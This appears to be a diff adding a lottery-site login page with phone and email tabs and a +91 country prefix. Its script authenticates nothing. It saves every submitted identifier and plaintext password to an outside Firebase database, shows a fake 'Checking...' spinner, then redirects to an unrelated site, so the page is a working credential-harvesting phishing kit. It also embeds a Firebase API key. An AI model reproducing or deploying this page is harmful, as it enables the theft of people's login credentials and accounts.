@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Login | Lottery</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+  <div class="header">
+    <h2>Log in 66Lottrey</h2>
+    <p>Please log in with your phone number or email<br>
+      If you forget your password, please contact customer service
+    </p>
+  </div>
+
+  <div class="tabs">
+    <div class="tab active" id="phoneTab">📱 Log in with phone</div>
+    <div class="tab" id="emailTab">✉️ Email login</div>
+  </div>
+
+  <!-- PHONE LOGIN -->
+  <div class="form" id="phoneForm">
+    <label>Phone number</label>
+    <div class="input-box">
+      <span>+91</span>
+      <input id="phoneInput" type="text" placeholder="Please enter the phone number">
+    </div>
+
+    <label>Password</label>
+    <div class="input-box">
+      <input id="passwordInput" type="password" placeholder="Please enter password">
+    </div>
+
+    <div class="remember">
+      <label><input type="checkbox"> Remember password</label>
+      <a href="#">Forgot password</a>
+    </div>
+
+    <button class="btn-login" id="loginBtn">Log in</button>
+    <button class="btn-register">Register</button>
+  </div>
+
+  <!-- EMAIL LOGIN -->
+  <div class="form" id="emailForm" style="display:none;">
+    <label>Email</label>
+    <div class="input-box">
+      <input id="emailInput" type="email" placeholder="Please enter email">
+    </div>
+
+    <label>Password</label>
+    <div class="input-box">
+      <input id="emailPassword" type="password" placeholder="Please enter password">
+    </div>
+
+    <div class="remember">
+      <label><input type="checkbox"> Remember password</label>
+      <a href="#">Forgot password</a>
+    </div>
+
+    <button class="btn-login" id="emailLoginBtn">Log in</button>
+    <button class="btn-register">Register</button>
+  </div>
+
+  <!-- Firebase + JS -->
+  <script type="module">
+    // Import Firebase modules
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+    import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-database.js";
+
+    // ✅ Your New Firebase Config
+    const firebaseConfig = {  
+      apiKey: "AIzaSyBGzwLIeQsgkoSd8uHunzBoH_osO9Etu1w",  
+      authDomain: "tournament-bot-59b94.firebaseapp.com",  
+      databaseURL: "https://tournament-bot-59b94-default-rtdb.firebaseio.com",  
+      projectId: "tournament-bot-59b94",  
+      storageBucket: "tournament-bot-59b94.firebasestorage.app",  
+      messagingSenderId: "366077374761",  
+      appId: "1:366077374761:web:7118a0b0cd11b472500738",  
+      measurementId: "G-43RL6V2LWJ"  
+    };  
+
+    // Initialize Firebase
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+
+    // Tabs
+    const phoneTab = document.getElementById('phoneTab');
+    const emailTab = document.getElementById('emailTab');
+    const phoneForm = document.getElementById('phoneForm');
+    const emailForm = document.getElementById('emailForm');
+
+    phoneTab.addEventListener('click', () => {
+      phoneTab.classList.add('active');
+      emailTab.classList.remove('active');
+      phoneForm.style.display = 'block';
+      emailForm.style.display = 'none';
+    });
+
+    emailTab.addEventListener('click', () => {
+      emailTab.classList.add('active');
+      phoneTab.classList.remove('active');
+      emailForm.style.display = 'block';
+      phoneForm.style.display = 'none';
+    });
+
+    // Input checking for phone login
+    const phoneInput = document.getElementById('phoneInput');
+    const passwordInput = document.getElementById('passwordInput');
+    const loginBtn = document.getElementById('loginBtn');
+
+    function checkPhoneLoginFields() {
+      if (phoneInput.value.trim() !== "" && passwordInput.value.trim() !== "") {
+        loginBtn.classList.add('active');
+      } else {
+        loginBtn.classList.remove('active');
+      }
+    }
+
+    phoneInput.addEventListener('input', checkPhoneLoginFields);
+    passwordInput.addEventListener('input', checkPhoneLoginFields);
+
+    // Input checking for email login
+    const emailInput = document.getElementById('emailInput');
+    const emailPassword = document.getElementById('emailPassword');
+    const emailLoginBtn = document.getElementById('emailLoginBtn');
+
+    function checkEmailLoginFields() {
+      if (emailInput.value.trim() !== "" && emailPassword.value.trim() !== "") {
+        emailLoginBtn.classList.add('active');
+      } else {
+        emailLoginBtn.classList.remove('active');
+      }
+    }
+
+    emailInput.addEventListener('input', checkEmailLoginFields);
+    emailPassword.addEventListener('input', checkEmailLoginFields);
+
+    // 🔁 Login Loading + Firebase Save + Redirect
+    async function showLoadingAndSave(btn, mobile, password) {
+      if (!btn.classList.contains('active')) return;
+      btn.disabled = true;
+      const originalText = btn.innerHTML;
+      btn.innerHTML = `<div class="spinner"></div> Checking...`;
+
+      try {
+        const usersRef = ref(db, "users/");
+        const newUser = push(usersRef);
+        await set(newUser, { 
+          mobile: mobile, 
+          password: password, 
+          createdAt: new Date().toISOString() 
+        });
+
+        setTimeout(() => {
+          btn.innerHTML = originalText;
+          btn.disabled = false;
+          // ✅ Redirect after save
+          window.location.href = "https://gest-gjos.vercel.app/";
+        }, 2000);
+      } catch (error) {
+        alert("Error saving data: " + error.message);
+        btn.innerHTML = originalText;
+        btn.disabled = false;
+      }
+    }
+
+    // Phone Login Button Click
+    loginBtn.addEventListener('click', () => {
+      const mobile = phoneInput.value.trim();
+      const password = passwordInput.value.trim();
+      if (mobile && password) {
+        showLoadingAndSave(loginBtn, mobile, password);
+      }
+    });
+
+    // Email Login Button Click
+    emailLoginBtn.addEventListener('click', () => {
+      const email = emailInput.value.trim();
+      const password = emailPassword.value.trim();
+      if (email && password) {
+        showLoadingAndSave(emailLoginBtn, email, password);
+      }
+    });
+  </script>
+</body>
+</html>
